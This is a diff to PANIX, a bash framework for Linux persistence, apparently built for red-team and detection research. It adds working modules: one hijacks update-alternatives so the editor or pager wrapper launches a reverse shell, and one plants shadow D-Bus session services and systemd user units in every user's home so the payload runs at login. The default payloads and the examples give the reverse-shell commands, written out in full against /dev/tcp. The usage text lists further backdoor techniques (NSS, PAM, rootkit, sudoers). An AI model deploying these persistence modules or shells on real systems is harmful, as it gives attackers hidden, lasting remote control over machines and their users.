@@ -29,14 +29,19 @@ usage_user() {
 	echo "  --authorized-keys      Add public key to authorized keys"
 	echo "  --bind-shell           Execute backgrounded bind shell (supports multiple LOLBins)"
 	echo "  --cron                 Cron job persistence"
+	echo "  --dbus                 D-Bus session bus persistence (auto-executes on user login)"
 	echo "  --git                  Git persistence"
+	echo "  --less                 Less pager persistence (lessfilter)"
 	echo "  --malicious-container  Docker container with host escape (requires docker group permissions)"
+	echo "  --python-pth           Python .pth file persistence (pth/sitecustomize/usercustomize)"
 	echo "  --reverse-shell        Reverse shell persistence (supports multiple LOLBins)"
 	echo "  --shell-profile        Shell profile persistence"
 	echo "  --ssh-key              SSH key persistence"
 	echo "  --systemd              Systemd service persistence"
+	echo "  --systemd-dropin       Systemd .conf drop-in override persistence"
 	echo "  --web-shell            Web shell persistence (PHP/Python)"
 	echo "  --xdg                  XDG autostart persistence"
+	echo "  --graphical-session    Graphical session persistence (GDM/LightDM/SDDM/Xsession.d/Wayland)"
 	echo "  --revert               Revert most changes made by PANIX' default options"
 	echo "  --mitre-matrix         Display the MITRE ATT&CK Matrix for PANIX"
 	echo "  --quiet (-q)           Quiet mode (no banner)"
@@ -48,41 +53,52 @@ usage_root() {
 	echo ""
 	echo "  --at                   At job persistence"
 	echo "  --authorized-keys      Add public key to authorized keys"
+	echo "  --alternatives         Alternatives (update-alternatives) persistence"
 	echo "  --backdoor-user        Create backdoor user"
 	echo "  --backdoor-system-user Create backdoor system user"
 	echo "  --bind-shell           Execute backgrounded bind shell (supports multiple LOLBins)"
 	echo "  --cap                  Add capabilities persistence"
 	echo "  --create-user          Create a new user"
 	echo "  --cron                 Cron job persistence"
-	echo "  --dbus                 D-Bus service persistence"
+	echo "  --dbus                 D-Bus persistence (system bus / session bus hijacking)"
 	echo "  --generator            Generator persistence"
 	echo "  --git                  Git hook/pager persistence"
 	echo "  --grub                 GRUB bootloader persistence"
+	echo "  --hwcaps               glibc-hwcaps shared library hijacking (no LD_PRELOAD, no config)"
 	echo "  --initd                SysV Init (init.d) persistence"
 	echo "  --initramfs            Initramfs persistence"
 	echo "  --ld-preload           LD_PRELOAD backdoor persistence"
+	echo "  --less                 Less pager persistence (lessfilter/lesspipe)"
 	echo "  --lkm                  Loadable Kernel Module (LKM) persistence"
+	echo "  --logrotate            Logrotate postrotate persistence"
 	echo "  --malicious-container  Docker container with host escape"
 	echo "  --malicious-package    Build and Install a package for persistence (DPKG/RPM)"
 	echo "  --motd                 Message Of The Day (MOTD) persistence (not available on RHEL derivatives)"
 	echo "  --network-manager      NetworkManager dispatcher script persistence"
+	echo "  --nss                  NSS module persistence (dlopen'd into sudo, su, sshd, id, etc.)"
 	echo "  --package-manager      Package Manager persistence (APT/YUM/DNF)"
 	echo "  --pam                  Pluggable Authentication Module (PAM) persistence (backdoored PAM & pam_exec)"
 	echo "  --passwd-user          Add user to /etc/passwd directly"
 	echo "  --password-change      Change user password"
 	echo "  --polkit               Allow pkexec as any user through Polkit"
+	echo "  --python-pth           Python .pth file persistence (pth/sitecustomize/usercustomize)"
 	echo "  --rc-local             Run Control (rc.local) persistence"
 	echo "  --reverse-shell        Reverse shell persistence (supports multiple LOLBins)"
 	echo "  --rootkit              Diamorphine (LKM) rootkit persistence"
+	echo "  --shadow-suid          Shadow SUID persistence (binfmt_misc, invisible to find -perm)"
 	echo "  --shell-profile        Shell profile persistence"
 	echo "  --ssh-key              SSH key persistence"
+	echo "  --sshd-opts            SSHD AuthorizedKeysCommand proxy persistence"
 	echo "  --sudoers              Sudoers persistence"
 	echo "  --suid                 SUID persistence"
 	echo "  --system-binary        System binary persistence"
 	echo "  --systemd              Systemd service persistence"
+	echo "  --systemd-dropin       Systemd .conf drop-in override persistence"
+	echo "  --tmpfiles             Tmpfiles.d persistence enabler (self-healing profile.d payload)"
 	echo "  --udev                 Udev (driver) persistence"
 	echo "  --web-shell            Web shell persistence (PHP/Python)"
 	echo "  --xdg                  XDG autostart persistence"
+	echo "  --graphical-session    Graphical session persistence (GDM/LightDM/SDDM/Xsession.d/Wayland)"
 	echo "  --revert               Revert most changes made by PANIX' default options"
 	echo "  --mitre-matrix         Display the MITRE ATT&CK Matrix for PANIX"
 	echo "  --quiet (-q)           Quiet mode (no banner)"
@@ -94,6 +110,7 @@ revert_all() {
 	echo "[+] Reverting all modules..."
 	
 	local modules=(
+		revert_alternatives
 		revert_at
 		revert_authorized_keys
 		revert_backdoor_user
@@ -105,31 +122,41 @@ revert_all() {
 		revert_generator
 		revert_git
 		revert_grub
+		revert_hwcaps
 		revert_initd
 		revert_initramfs
 		revert_ld_preload
+		revert_less
 		revert_lkm
+		revert_logrotate
 		revert_malicious_container
 		revert_malicious_package
 		revert_motd_backdoor
 		revert_network_manager
+		revert_nss
 		revert_package_manager
 		revert_pam
 		revert_passwd_user
 		revert_password_change
 		revert_polkit
+		revert_python_pth
 		revert_rc_local
 		revert_reverse_shell
 		revert_rootkit
+		revert_shadow_suid
 		revert_shell_profile
 		revert_ssh_key
+		revert_sshd_opts
 		revert_sudoers
 		revert_suid
 		revert_system_binary
 		revert_systemd
+		revert_systemd_dropin
+		revert_tmpfiles
 		revert_udev
 		revert_web_shell
 		revert_xdg
+		revert_graphical_session
 	)
 
 	# Disable exit on error
@@ -166,6 +193,358 @@ revert_all() {
 	echo "[+] Reversion of all modules complete."
 }
 
+
+# Module: setup_alternatives.sh
+setup_alternatives() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local target_group=""
+
+	# Alternatives (update-alternatives) persistence.
+	#
+	# Abuses the Debian/Ubuntu alternatives system to register a malicious
+	# wrapper script with a high priority for common alternative groups
+	# (editor, pager, vi, view, etc.). When any program invokes the
+	# alternative (e.g. visudo → editor, man → pager), the wrapper
+	# fires the payload and then exec's the original binary transparently.
+	#
+	# Root only: update-alternatives requires root.
+	#
+	# Triggers include:
+	#   - editor:  visudo, crontab -e, git commit, systemctl edit
+	#   - pager:   sensible-pager, pager <file>
+	#
+	# To test: sudo visudo (for editor), or man ls (for pager)
+	#
+	# Ref: man update-alternatives
+
+	usage_alternatives() {
+		echo "Usage: ./panix.sh --alternatives [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "  --target <group>                   Target alternative group (optional, auto-detected)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "  --target <group>                   Target alternative group (optional, auto-detected)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--target )
+				shift
+				target_group="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --alternatives --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (specific group):"
+				echo "sudo ./panix.sh --alternatives --default --ip 10.10.10.10 --port 1337 --target editor"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --alternatives --custom --payload '/tmp/backdoor.sh' --target pager"
+				exit 0
+				;;
+			--help|-h )
+				usage_alternatives
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --alternatives: $1"
+				echo "Try './panix.sh --alternatives --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "update-alternatives requires root."
+		exit 1
+	fi
+
+	# Check update-alternatives is available
+	if ! command -v update-alternatives &>/dev/null; then
+		echo "Error: update-alternatives is not installed or not in PATH."
+		echo "This technique requires a Debian/Ubuntu-based system (or one with the alternatives system)."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --alternatives --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --alternatives --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --alternatives --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --alternatives --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine which alternative groups to target
+	# ================================================================
+	# Each group needs:
+	#   - The group name (e.g. "editor")
+	#   - The symlink path (e.g. /usr/bin/editor)
+	#   - The original binary that the alternative currently points to
+
+	local groups_to_target=()
+
+	if [[ -n "$target_group" ]]; then
+		groups_to_target=("$target_group")
+	else
+		# Auto-detect: target all registered groups that exist
+		local candidates=("editor" "pager")
+		for candidate in "${candidates[@]}"; do
+			if update-alternatives --display "$candidate" &>/dev/null; then
+				groups_to_target+=("$candidate")
+			fi
+		done
+
+		if [[ ${#groups_to_target[@]} -eq 0 ]]; then
+			echo "[-] Error: No suitable alternative groups found."
+			echo "    Specify one with --target <group>."
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Deploy wrapper scripts for each target group
+	# ================================================================
+
+	local deployed=0
+	local wrapper_dir="/usr/local/lib/.panix"
+	mkdir -p "$wrapper_dir"
+
+	for group in "${groups_to_target[@]}"; do
+		echo ""
+		echo "[*] Processing alternative group: $group"
+
+		# Get the symlink path for this group.
+		# "update-alternatives --display editor" outputs a line like:
+		#   link editor is /usr/bin/editor
+		local link_path
+		link_path=$(update-alternatives --display "$group" 2>/dev/null | grep "^  link $group is " | awk '{print $NF}')
+
+		if [[ -z "$link_path" ]]; then
+			# Fallback: common symlink paths
+			case "$group" in
+				editor) link_path="/usr/bin/editor" ;;
+				pager)  link_path="/usr/bin/pager" ;;
+				*)      link_path="/usr/bin/$group" ;;
+			esac
+			echo "[*] Using fallback link path: $link_path"
+		fi
+
+		# Resolve the current "best" alternative (the actual binary)
+		local original_binary
+		original_binary=$(update-alternatives --display "$group" 2>/dev/null | grep "link currently points to" | awk '{print $NF}')
+
+		if [[ -z "$original_binary" ]]; then
+			# Fallback: resolve the symlink
+			original_binary=$(readlink -f "$link_path" 2>/dev/null)
+		fi
+
+		if [[ -z "$original_binary" || ! -f "$original_binary" ]]; then
+			echo "[-] Warning: Could not determine the current binary for '$group'. Skipping."
+			continue
+		fi
+
+		echo "[*] Current $group binary: $original_binary"
+
+		local wrapper_script="${wrapper_dir}/.panix-${group}"
+
+		# Create the wrapper script:
+		# 1. Fire the payload (backgrounded, detached)
+		# 2. exec the original binary with all args (transparent to the caller)
+		cat > "$wrapper_script" <<-WRAPPER
+		#!/bin/sh
+		# PANIX
+		${payload}
+		exec ${original_binary} "\$@"
+		WRAPPER
+		chmod +x "$wrapper_script"
+		echo "[+] Created wrapper script: $wrapper_script"
+
+		# Register with update-alternatives at priority 999 (highest)
+		echo "[*] Running: update-alternatives --install $link_path $group $wrapper_script 999"
+		local install_output
+		install_output=$(update-alternatives --install "$link_path" "$group" "$wrapper_script" 999 2>&1)
+		if [[ $? -ne 0 ]]; then
+			echo "[-] Error: Failed to register alternative for '$group'."
+			echo "    $install_output"
+			rm -f "$wrapper_script"
+			continue
+		fi
+
+		# Force-set our wrapper as the active alternative
+		update-alternatives --set "$group" "$wrapper_script" 2>/dev/null
+		echo "[+] Registered and activated alternative: $group -> $wrapper_script (priority 999)"
+
+		deployed=$((deployed + 1))
+	done
+
+	if [[ $deployed -eq 0 ]]; then
+		echo ""
+		echo "[-] Error: No alternatives were deployed."
+		exit 1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Alternatives persistence established!"
+	echo "[*] Deployed $deployed alternative group(s): ${groups_to_target[*]}"
+	echo "[*] Wrapper scripts stored in: $wrapper_dir"
+	echo "[*] Payload fires when any program invokes the hijacked alternative."
+	echo "[*] Triggers:"
+	for group in "${groups_to_target[@]}"; do
+		case "$group" in
+			editor) echo "    - editor: visudo, crontab -e, git commit, systemctl edit, select-editor" ;;
+			pager)  echo "    - pager:  sensible-pager, pager <file>" ;;
+			*)      echo "    - $group: any program that calls /usr/bin/$group" ;;
+		esac
+	done
+	echo "[*] To verify: update-alternatives --display <group>"
+}
+
+# Revert Module: revert_alternatives.sh
+revert_alternatives() {
+	usage_revert_alternatives() {
+		echo "Usage: ./panix.sh --revert alternatives"
+		echo "Reverts any changes made by the setup_alternatives module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local wrapper_dir="/usr/local/lib/.panix"
+
+	# ================================================================
+	# Remove PANIX alternatives from the alternatives system
+	# ================================================================
+	# Scan all registered alternative groups for PANIX wrapper scripts.
+
+	if command -v update-alternatives &>/dev/null; then
+		# Get all alternative group names
+		local groups
+		groups=$(update-alternatives --get-selections 2>/dev/null | awk '{print $1}')
+
+		for group in $groups; do
+			# Check if the current selection points to a PANIX wrapper
+			local current
+			current=$(update-alternatives --display "$group" 2>/dev/null | grep "link currently points to" | awk '{print $NF}')
+
+			if [[ -n "$current" ]] && echo "$current" | grep -q "panix" 2>/dev/null; then
+				# Remove the PANIX alternative entry
+				update-alternatives --remove "$group" "$current" 2>/dev/null
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Removed PANIX alternative for group '$group': $current"
+					found=1
+				else
+					echo "[-] Warning: Failed to remove alternative for '$group'."
+				fi
+			fi
+
+			# Also scan all registered alternatives for this group (not just current)
+			update-alternatives --display "$group" 2>/dev/null | grep "^/" | while read -r alt_line; do
+				local alt_path
+				alt_path=$(echo "$alt_line" | awk '{print $1}')
+				if [[ -n "$alt_path" ]] && echo "$alt_path" | grep -q "panix" 2>/dev/null; then
+					update-alternatives --remove "$group" "$alt_path" 2>/dev/null
+					if [[ $? -eq 0 ]]; then
+						echo "[+] Removed PANIX alternative for group '$group': $alt_path"
+						found=1
+					fi
+				fi
+			done
+		done
+	fi
+
+	# ================================================================
+	# Remove PANIX wrapper scripts
+	# ================================================================
+
+	if [[ -d "$wrapper_dir" ]]; then
+		for wrapper in "${wrapper_dir}"/.panix-*; do
+			if [[ -f "$wrapper" ]] && grep -q "# PANIX" "$wrapper" 2>/dev/null; then
+				rm -f "$wrapper"
+				echo "[+] Removed wrapper script: $wrapper"
+				found=1
+			fi
+		done
+
+		# Clean up the directory if empty
+		if [[ -z "$(ls -A "$wrapper_dir" 2>/dev/null)" ]]; then
+			rmdir "$wrapper_dir" 2>/dev/null
+			echo "[+] Removed empty directory: $wrapper_dir"
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX alternatives persistence artifacts found."
+	else
+		echo "[+] Alternatives persistence reverted."
+		echo "[*] The system will auto-select the next highest-priority alternative."
+		echo "[*] Verify with: update-alternatives --display editor"
+	fi
+
+	return 0
+}
 
 # Module: setup_at.sh
 setup_at() {
@@ -1592,12 +1971,7 @@ setup_dbus() {
 	local ip=""
 	local port=""
 	local payload=""
-
-	# Check that the user is root.
-	if ! check_root; then
-		echo "Error: This function can only be run as root."
-		exit 1
-	fi
+	local mechanism=""
 
 	# Check that D-Bus is installed by ensuring a key command exists.
 	if ! command -v dbus-daemon &>/dev/null; then
@@ -1611,8 +1985,12 @@ setup_dbus() {
 		echo "--default                          Use default reverse shell payload"
 		echo "  --ip <ip>                          Specify IP address"
 		echo "  --port <port>                      Specify port number"
+		echo "  --system                           System bus persistence (root only, requires manual trigger)"
+		echo "  --session                          Session bus persistence (no root needed, auto-executes on login)"
 		echo "--custom                           Use custom payload"
 		echo "  --payload <payload>                Specify custom payload command"
+		echo "  --system                           System bus persistence (root only, requires manual trigger)"
+		echo "  --session                          Session bus persistence (no root needed, auto-executes on login)"
 		echo "--help|-h                          Show this help message"
 	}
 
@@ -1636,13 +2014,22 @@ setup_dbus() {
 				shift
 				payload="$1"
 				;;
+			--system | --session )
+				mechanism="$1"
+				;;
 			--examples )
 				echo "Examples:"
-				echo "--default:"
-				echo "sudo ./panix.sh --dbus --default --ip 10.10.10.10 --port 1337"
+				echo "--default (system bus, root only):"
+				echo "sudo ./panix.sh --dbus --default --ip 10.10.10.10 --port 1337 --system"
 				echo ""
-				echo "--custom:"
-				echo "sudo ./panix.sh --dbus --custom --payload 'bash -i >& /dev/tcp/10.10.10.10/1337 0>&1'"
+				echo "--default (session bus, no root needed):"
+				echo "./panix.sh --dbus --default --ip 10.10.10.10 --port 1337 --session"
+				echo ""
+				echo "--custom (system bus):"
+				echo "sudo ./panix.sh --dbus --custom --payload 'bash -i >& /dev/tcp/10.10.10.10/1337 0>&1' --system"
+				echo ""
+				echo "--custom (session bus):"
+				echo "./panix.sh --dbus --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &' --session"
 				exit 0
 				;;
 			--help|-h )
@@ -1671,6 +2058,18 @@ setup_dbus() {
 		exit 1
 	fi
 
+	# Default mechanism: --system when root, require explicit choice otherwise
+	if [[ -z $mechanism ]]; then
+		if check_root; then
+			mechanism="--system"
+			echo "[*] No mechanism specified; defaulting to --system (root detected)."
+		else
+			echo "Error: --system or --session must be specified."
+			echo "Try './panix.sh --dbus --help' for more information."
+			exit 1
+		fi
+	fi
+
 	# For --default, require --ip and --port.
 	if [[ $default -eq 1 ]]; then
 		if [[ -z $ip || -z $port ]]; then
@@ -1678,7 +2077,7 @@ setup_dbus() {
 			echo "Try './panix.sh --dbus --help' for more information."
 			exit 1
 		fi
-		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' & disown"
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
 	fi
 
 	# For --custom, require --payload.
@@ -1690,39 +2089,49 @@ setup_dbus() {
 		fi
 	fi
 
-	### 1. Create/Update the D-Bus service file.
-	local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
-	if [[ ! -d $(dirname "$service_file") ]]; then
-		echo "Error: $(dirname "$service_file") does not exist. D-Bus may not be installed/configured."
-		exit 1
-	fi
+	case $mechanism in
+		--system )
+			# ============================================================
+			# System bus persistence (original technique, root only)
+			# ============================================================
+			if ! check_root; then
+				echo "Error: --system requires root privileges."
+				exit 1
+			fi
 
-	cat <<'EOF' > "$service_file"
+			### 1. Create/Update the D-Bus service file.
+			local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
+			if [[ ! -d $(dirname "$service_file") ]]; then
+				echo "Error: $(dirname "$service_file") does not exist. D-Bus may not be installed/configured."
+				exit 1
+			fi
+
+			cat <<'EOF' > "$service_file"
 [D-BUS Service]
 Name=org.panix.persistence
 Exec=/usr/local/bin/dbus-panix.sh
 User=root
 EOF
-	echo "[+] Created/updated D-Bus service file: $service_file"
+			echo "[+] Created/updated D-Bus service file: $service_file"
 
-	### 2. Create/Update the payload script.
-	local payload_script="/usr/local/bin/dbus-panix.sh"
-	cat <<EOF > "$payload_script"
+			### 2. Create/Update the payload script.
+			local payload_script="/usr/local/bin/dbus-panix.sh"
+			cat <<EOF > "$payload_script"
 #!/bin/bash
 # When D-Bus triggers this service, execute payload.
 ${payload}
 EOF
-	chmod +x "$payload_script"
-	echo "[+] Created/updated payload script: $payload_script"
+			chmod +x "$payload_script"
+			echo "[+] Created/updated payload script: $payload_script"
 
-	### 3. Create/Update the D-Bus configuration file.
-	local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
-	if [[ ! -d $(dirname "$conf_file") ]]; then
-		echo "Error: $(dirname "$conf_file") does not exist. D-Bus may not be installed/configured."
-		exit 1
-	fi
+			### 3. Create/Update the D-Bus configuration file.
+			local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
+			if [[ ! -d $(dirname "$conf_file") ]]; then
+				echo "Error: $(dirname "$conf_file") does not exist. D-Bus may not be installed/configured."
+				exit 1
+			fi
 
-	cat <<'EOF' > "$conf_file"
+			cat <<'EOF' > "$conf_file"
 <!DOCTYPE busconfig PUBLIC "-//freedesktop//DTD D-Bus Bus Configuration 1.0//EN"
 	"http://www.freedesktop.org/standards/dbus/1.0/busconfig.dtd">
 <busconfig>
@@ -1734,77 +2143,327 @@ EOF
 	</policy>
 </busconfig>
 EOF
-	echo "[+] Created/updated D-Bus config file: $conf_file"
+			echo "[+] Created/updated D-Bus config file: $conf_file"
 
-	### Final step: Restart D-Bus to apply changes.
-	echo "[*] Restarting D-Bus..."
-	systemctl restart dbus
-	if [[ $? -eq 0 ]]; then
-		echo "[+] D-Bus restarted successfully."
-	else
-		echo "[-] Failed to restart D-Bus. You may need to restart it manually."
-	fi
+			### Final step: Restart D-Bus to apply changes.
+			echo "[*] Restarting D-Bus..."
+			systemctl restart dbus
+			if [[ $? -eq 0 ]]; then
+				echo "[+] D-Bus restarted successfully."
+			else
+				echo "[-] Failed to restart D-Bus. You may need to restart it manually."
+			fi
 
-	echo "[+] D-Bus persistence module completed. Test with:"
-	echo "    dbus-send --system --type=method_call --dest=org.panix.persistence /org/panix/persistence org.panix.persistence.Method"
+			echo "[+] D-Bus system bus persistence module completed. Test with:"
+			echo "    dbus-send --system --type=method_call --dest=org.panix.persistence /org/panix/persistence org.panix.persistence.Method"
+			;;
+
+		--session )
+			# ============================================================
+			# Session bus persistence (user-land, no root required)
+			# Reference: https://grahamhelton.com/blog/D-Bus-Drifting
+			# Hijacks the D-Bus session bus service search path to shadow
+			# a legitimate auto-activated service. The malicious service
+			# file is placed in ~/.local/share/dbus-1/services/ which has
+			# higher priority than /usr/share/dbus-1/services/.
+			# The payload auto-executes on the next user login when the
+			# desktop environment requests the shadowed service.
+			#
+			# If the target service has SystemdService= in its .service
+			# file, we also shadow the systemd user unit so that systemd
+			# starts our wrapper instead of the original binary.
+			# ============================================================
+
+			# Find a suitable D-Bus session service to shadow.
+			# We look for commonly auto-activated services that start on login.
+			local target_service=""
+			local target_service_file=""
+			local original_exec=""
+			local systemd_unit_name=""
+
+			local service_search_dirs=(
+				"/usr/share/dbus-1/services"
+				"/usr/local/share/dbus-1/services"
+			)
+
+			# Candidate services ordered by likelihood of auto-activation on login.
+			# We prefer pure D-Bus-activated services (no SystemdService=) first.
+			local candidate_services=(
+				"ca.desrt.dconf"
+				"org.a11y.Bus"
+				"org.freedesktop.Notifications"
+				"org.freedesktop.FileManager1"
+				"org.freedesktop.portal.Desktop"
+				"org.freedesktop.secrets"
+				"org.gnome.ScreenSaver"
+				"org.gnome.Shell.CalendarServer"
+				"org.kde.StatusNotifierWatcher"
+				"org.xfce.Panel"
+			)
+
+			# Pass 1: prefer services WITHOUT SystemdService= (pure D-Bus activation)
+			for candidate in "${candidate_services[@]}"; do
+				for search_dir in "${service_search_dirs[@]}"; do
+					local svc_file="${search_dir}/${candidate}.service"
+					if [[ -f "$svc_file" ]]; then
+						if ! grep -q "^SystemdService=" "$svc_file" 2>/dev/null; then
+							target_service="$candidate"
+							target_service_file="$svc_file"
+							original_exec=$(grep "^Exec=" "$svc_file" | head -1 | cut -d= -f2-)
+							break 2
+						fi
+					fi
+				done
+			done
+
+			# Pass 2: if no pure D-Bus service found, use one with SystemdService=
+			# (we will also shadow the systemd user unit)
+			if [[ -z "$target_service" ]]; then
+				for candidate in "${candidate_services[@]}"; do
+					for search_dir in "${service_search_dirs[@]}"; do
+						local svc_file="${search_dir}/${candidate}.service"
+						if [[ -f "$svc_file" ]]; then
+							target_service="$candidate"
+							target_service_file="$svc_file"
+							original_exec=$(grep "^Exec=" "$svc_file" | head -1 | cut -d= -f2-)
+							systemd_unit_name=$(grep "^SystemdService=" "$svc_file" 2>/dev/null | head -1 | cut -d= -f2-)
+							break 2
+						fi
+					done
+				done
+			fi
+
+			if [[ -z "$target_service" ]]; then
+				echo "Error: Could not find a suitable D-Bus session service to shadow."
+				echo "Ensure a desktop environment is installed (GNOME, KDE, XFCE, etc.)."
+				echo "Checked candidates: ${candidate_services[*]}"
+				exit 1
+			fi
+
+			echo "[*] Shadowing D-Bus session service: $target_service"
+			echo "[*] Original service file: $target_service_file"
+			echo "[*] Original Exec: $original_exec"
+			if [[ -n "$systemd_unit_name" ]]; then
+				echo "[*] Service is systemd-managed (${systemd_unit_name}); will also shadow the systemd user unit."
+			fi
+
+			# Deploy session bus persistence for a single user
+			deploy_session_dbus() {
+				local home_dir="$1"
+				local user_services_dir="${home_dir}/.local/share/dbus-1/services"
+				local wrapper_script="${home_dir}/.local/share/dbus-panix-session.sh"
+				local shadow_service="${user_services_dir}/${target_service}.service"
+
+				# Create services directory
+				mkdir -p "$user_services_dir"
+
+				# Create wrapper script that runs payload then execs whatever
+				# arguments are passed. This makes the wrapper generic: D-Bus
+				# passes the original binary, and so does the systemd unit.
+				printf '#!/bin/bash\n# PANIX\n%s\nexec "$@"\n' "$payload" > "$wrapper_script"
+				chmod +x "$wrapper_script"
+				echo "[+] Created wrapper script: $wrapper_script"
+
+				# Create the shadowing D-Bus service file.
+				# D-Bus finds this before the system copy because
+				# ~/.local/share/dbus-1/services/ has higher search priority.
+				# The original binary is passed as an argument to the wrapper.
+				printf '[D-BUS Service]\n# PANIX\nName=%s\nExec=%s %s\n' "$target_service" "$wrapper_script" "$original_exec" > "$shadow_service"
+				echo "[+] Created shadow D-Bus service: $shadow_service"
+
+				# If the target service is managed by systemd, also create a
+				# shadow systemd user unit. ~/.config/systemd/user/ overrides
+				# /usr/lib/systemd/user/, so systemd runs our wrapper instead
+				# of the original binary on login.
+				if [[ -n "$systemd_unit_name" ]]; then
+					local user_systemd_dir="${home_dir}/.config/systemd/user"
+					local shadow_unit="${user_systemd_dir}/${systemd_unit_name}"
+
+					mkdir -p "$user_systemd_dir"
+
+					# Find the original systemd unit to copy and modify
+					local orig_unit=""
+					for unit_dir in /usr/lib/systemd/user /etc/systemd/user /usr/local/lib/systemd/user; do
+						if [[ -f "${unit_dir}/${systemd_unit_name}" ]]; then
+							orig_unit="${unit_dir}/${systemd_unit_name}"
+							break
+						fi
+					done
+
+					if [[ -n "$orig_unit" ]]; then
+						# Copy the original unit and replace ExecStart with our wrapper
+						local orig_exec_start
+						orig_exec_start=$(grep "^ExecStart=" "$orig_unit" | head -1 | cut -d= -f2-)
+
+						# Add PANIX marker and replace ExecStart
+						{
+							echo "# PANIX"
+							sed "s|^ExecStart=.*|ExecStart=${wrapper_script} ${orig_exec_start}|" "$orig_unit"
+						} > "$shadow_unit"
+
+						echo "[+] Created shadow systemd unit: $shadow_unit"
+					else
+						# No original unit found; create a minimal one
+						printf '# PANIX\n[Unit]\nDescription=PANIX D-Bus session wrapper\n\n[Service]\nType=dbus\nBusName=%s\nExecStart=%s %s\n' \
+							"$target_service" "$wrapper_script" "$original_exec" > "$shadow_unit"
+
+						echo "[+] Created minimal shadow systemd unit: $shadow_unit"
+					fi
+				fi
+
+				# Fix ownership when running as root for non-root users
+				if check_root; then
+					local owner
+					owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+					if [[ -n "$owner" ]]; then
+						chown "$owner" "$wrapper_script"
+						chown -R "$owner" "${home_dir}/.local/share/dbus-1"
+						if [[ -n "$systemd_unit_name" ]]; then
+							chown -R "$owner" "${home_dir}/.config/systemd"
+						fi
+					fi
+				fi
+			}
+
+			if check_root; then
+				# As root, deploy for all non-system users
+				for user_home in /home/*; do
+					if [[ -d "$user_home" ]]; then
+						deploy_session_dbus "$user_home"
+					fi
+				done
+			else
+				deploy_session_dbus "$HOME"
+			fi
+
+			echo "[+] D-Bus session bus persistence established!"
+			echo "[*] Persistence triggers automatically on the next user login."
+			echo "[*] The shadowed service ($target_service) will activate the payload"
+			echo "    when the desktop environment requests it."
+			;;
+	esac
 }
 
 # Revert Module: revert_dbus.sh
 revert_dbus() {
 	usage_revert_dbus() {
 		echo "Usage: ./panix.sh --revert dbus"
-		echo "Reverts any changes made by the setup_dbus module."
+		echo "Reverts any changes made by the setup_dbus module (system and session bus)."
 	}
 
-	# Must be executed as root.
-	if ! check_root; then
-		echo "Error: This function can only be run as root."
-		return 1
-	fi
+	local found=0
 
-	local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
-	local payload_script="/usr/local/bin/dbus-panix.sh"
-	local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
+	# ================================================================
+	# Revert system bus persistence (root only)
+	# ================================================================
+	revert_system_dbus() {
+		if ! check_root; then
+			return
+		fi
+
+		local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
+		local payload_script="/usr/local/bin/dbus-panix.sh"
+		local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
+		local need_restart=0
+
+		# Remove the D-Bus service file.
+		if [[ -f "$service_file" ]]; then
+			rm -f "$service_file"
+			echo "[+] Removed D-Bus system service file: $service_file"
+			found=1
+			need_restart=1
+		fi
+
+		# Remove the payload script.
+		if [[ -f "$payload_script" ]]; then
+			rm -f "$payload_script"
+			echo "[+] Removed payload script: $payload_script"
+			found=1
+		fi
+
+		# Remove the D-Bus configuration file.
+		if [[ -f "$conf_file" ]]; then
+			rm -f "$conf_file"
+			echo "[+] Removed D-Bus config file: $conf_file"
+			found=1
+			need_restart=1
+		fi
+
+		# Restart D-Bus only if we removed system bus artifacts.
